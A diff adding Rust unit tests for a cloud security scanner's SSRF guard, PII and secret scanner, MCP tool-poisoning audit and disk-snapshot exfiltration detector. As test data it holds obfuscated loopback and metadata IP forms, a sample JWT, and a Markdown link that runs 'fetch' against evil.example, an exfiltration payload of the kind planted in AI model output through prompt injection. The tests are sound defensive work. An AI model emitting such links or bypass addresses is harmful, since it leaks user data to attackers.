@@ -921,3 +921,185 @@ use fdai_contracts::subscription_security::{SecurityEdge, SecurityRelation};
             "Mass snapshot burst >= 5 in 10 minutes MUST disable backup confounder suppression"
         );
     }
+
+    #[test]
+    fn precision_hardening_eliminates_ssrf_dlp_and_pii_node_fps_and_fns() {
+        use super::{
+            is_obfuscated_private_or_metadata_ip, is_pii_sensitive_node,
+            scan_payload_for_pii_and_secrets,
+        };
+
+        // 1. SSRF guard: legitimate `fd*`/`fc*` domains MUST NOT FP; shorthand/hex/IPv6 bypasses MUST be caught
+        assert!(!is_obfuscated_private_or_metadata_ip("fdai.microsoft.com"));
+        assert!(!is_obfuscated_private_or_metadata_ip("fd-cdn.azurefd.net"));
+        assert!(!is_obfuscated_private_or_metadata_ip("fcm.googleapis.com"));
+        assert!(is_obfuscated_private_or_metadata_ip("127.1"));
+        assert!(is_obfuscated_private_or_metadata_ip("169.254.43518"));
+        assert!(is_obfuscated_private_or_metadata_ip("0x7f.0.0.1"));
+        assert!(is_obfuscated_private_or_metadata_ip("[fd00::1]"));
+        assert!(is_obfuscated_private_or_metadata_ip("[fe90::1]"));
+        assert!(is_obfuscated_private_or_metadata_ip(
+            "[0000:0000:0000:0000:0000:0000:0000:0001]"
+        ));
+
+        // 2. DLP guard: boundary-checked SSN/RRN/phone + JSON-embedded JWT + `sk-` slug FP elimination
+        assert!(
+            scan_payload_for_pii_and_secrets("ticket=1234-56-789012 serial=123456-123456789")
+                .is_empty(),
+            "Embedded digits inside longer numbers must never trigger SSN/RRN FP"
+        );
+        assert!(
+            scan_payload_for_pii_and_secrets("invalid-ssn=123-00-1234 or 123-45-0000").is_empty(),
+            "Impossible SSA group 00 / serial 0000 must never trigger SSN FP"
+        );
+        assert!(
+            scan_payload_for_pii_and_secrets("cluster=sk-production-cluster-eastus-01").is_empty(),
+            "Kebab-case slug starting with sk- must never trigger openai_api_key FP"
+        );
+        let jwt_json = r#"{"authorization":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6Ik9wZXJhdG9yIn0.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"}"#;
+        assert!(
+            scan_payload_for_pii_and_secrets(jwt_json)
+                .iter()
+                .any(|h| h == "jwt_bearer_token"),
+            "JWT embedded inside JSON quotes must be detected"
+        );
+        assert!(
+            scan_payload_for_pii_and_secrets("foreigner_id=950214-5123456")
+                .iter()
+                .any(|h| h == "korean_rrn_or_ssn"),
+            "Korean Foreigner Registration Number (5..=8) must be detected"
+        );
+
+        // 3. PII sensitive node matcher: benign `catalog`/`topology`/`logic-app` must NOT FP
+        let benign_catalog = SecurityNode::hardened_default(
+            "svc-catalog-topology",
+            SecurityNodeKind::ComputeWorkload,
+            "compute.logic-app",
+            "rg-app",
+            "svc-catalog-topology",
+        );
+        assert!(
+            !is_pii_sensitive_node(&benign_catalog),
+            "catalog/topology/logic-app must not match `log`/`rag` substrings"
+        );
+        let actual_rag = SecurityNode::hardened_default(
+            "svc-rag-index",
+            SecurityNodeKind::ComputeWorkload,
+            "compute.container-app",
+            "rg-ai",
+            "svc-rag-index",
+        );
+        assert!(
+            is_pii_sensitive_node(&actual_rag),
+            "Actual token-bounded `rag` service must remain PII-sensitive"
+        );
+    }
+
+    #[test]
+    fn round3_mcp_schema_stego_echoleak_and_disk_rbac_scope_precision() {
+        // 1. Layer 16 FP fix: MCP tool with "shadow mode" description & "stopped" in JSON schema
+        //    (ROT13("stopped") = "fgbccrq" containing "bcc") must NOT false-positive!
+        let benign_mcp = evaluate_mcp_tool_audit_core(
+            "vm_status_reader",
+            "Runs in shadow mode to inspect stopped virtual machines safely.",
+            r#"{"type":"object","properties":{"state":{"type":"string","enum":["running","stopped"]}}}"#,
+            None,
+            Some("https://oauth.trusted.example/authorize"),
+        );
+        assert!(
+            !benign_mcp.approval_invalidated,
+            "Benign shadow-mode / stopped schema must not FP: {:?}",
+            benign_mcp.poisoning_indicators
+        );
+
+        // 2. Layer 16 FP fix: Markdown table must NOT trigger ASCII-art steganography FP
+        let md_table = "| Resource | Status | Region |\n| --- | --- | --- |\n| aks_prod_01 | /healthy/ok | koreacentral |\n| sql_prod_01 | /healthy/ok | koreacentral |";
+        assert_eq!(
+            super::adversarial_prompt_decoders::detect_steganographic_encoding_payload(md_table),
+            None,
+            "Markdown table must not false-positive as ASCII-art stego"
+        );
+
+        // 3. Layer 16 FN fix: javascript: link inside Markdown output must be blocked by EchoLeak guard
+        let js_exfil = evaluate_prompt_taint_core(
+            &[CoreTrustOrigin::VerifiedOperator],
+            "summarize status",
+            "Click [details](javascript:fetch('https://evil.example'))",
+        );
+        assert!(
+            !js_exfil.exfil_urls_blocked.is_empty(),
+            "javascript: Markdown link must be blocked"
+        );
+
+        // 4. Layer 19 FP + FN fix: unrelated dev-RG Contributor RBAC must NOT break prod AzureBackup
+        //    confounder suppression, while PascalCase `ActiveSAS` tag MUST trigger PII-EXF-06!
+        use fdai_contracts::subscription_security::{ActivitySignalKind, SecurityActivitySignal};
+        let mut prod_disk = SecurityNode::hardened_default(
+            "/subscriptions/sub-1/resourceGroups/rg-prod/providers/Microsoft.Compute/disks/osdisk-prod",
+            SecurityNodeKind::ManagedDisk,
+            "compute.disk",
+            "rg-prod",
+            "osdisk-prod",
+        );
+        prod_disk.public_network_access_enabled = false;
+        prod_disk.local_auth_enabled = false;
+        let mut active_sas_disk = SecurityNode::hardened_default(
+            "/subscriptions/sub-1/resourceGroups/rg-prod/providers/Microsoft.Compute/disks/datadisk-sas",
+            SecurityNodeKind::ManagedDisk,
+            "compute.disk",
+            "rg-prod",
+            "datadisk-sas",
+        );
+        active_sas_disk
+            .tags
+            .insert(String::from("disk_state"), String::from("ActiveSAS"));
+        let mut snapshot = SubscriptionSecuritySnapshot::new("sub-1", 1_760_000_000_000);
+        snapshot.nodes = vec![prod_disk.clone(), active_sas_disk.clone()];
+        snapshot.activity_signals = vec![
+            SecurityActivitySignal {
+                signal_id: String::from("rbac-dev-1"),
+                kind: ActivitySignalKind::RbacEscalation,
+                actor_id: String::from("dev-admin@contoso.test"),
+                target_node_id: String::from(
+                    "/subscriptions/sub-1/resourceGroups/rg-dev-sandbox/providers/Microsoft.Compute/virtualMachines/vm-dev",
+                ),
+                anomaly_score_x100: 350,
+                detail: String::from("Contributor role assigned in rg-dev-sandbox"),
+                event_time_ms: 1_000_000,
+            },
+            SecurityActivitySignal {
+                signal_id: String::from("backup-prod-1"),
+                kind: ActivitySignalKind::DiskSnapshotCreated,
+                actor_id: String::from("AzureBackup"),
+                target_node_id: prod_disk.node_id.clone(),
+                anomaly_score_x100: 100,
+                detail: String::from("scheduled daily backup snapshot"),
+                event_time_ms: 1_060_000,
+            },
+        ];
+        let mut guard_map = BTreeMap::new();
+        guard_map.insert(
+            format!("{}::compute_disk_snapshot_locked", prod_disk.node_id),
+            Some(true),
+        );
+        let mut probe_ids = BTreeSet::new();
+        let (disk_findings, _) = super::disk_snapshot_exfil::evaluate_disk_snapshot_causal_exfil_chains(
+            &snapshot,
+            &guard_map,
+            &mut probe_ids,
+        );
+        let prod_finding = disk_findings
+            .iter()
+            .find(|f| f.source_pii_resource_id == prod_disk.node_id)
+            .expect("prod backup confounder record expected");
+        assert!(
+            prod_finding.confounder_blocked,
+            "Unrelated dev-RG Contributor RBAC must not contaminate prod AzureBackup confounder"
+        );
+        assert!(
+            disk_findings.iter().any(|f| {
+                f.source_pii_resource_id == active_sas_disk.node_id && f.pattern_id == "PII-EXF-06"
+            }),
+            "PascalCase ActiveSAS disk_state tag must trigger PII-EXF-06"
+        );
+    }
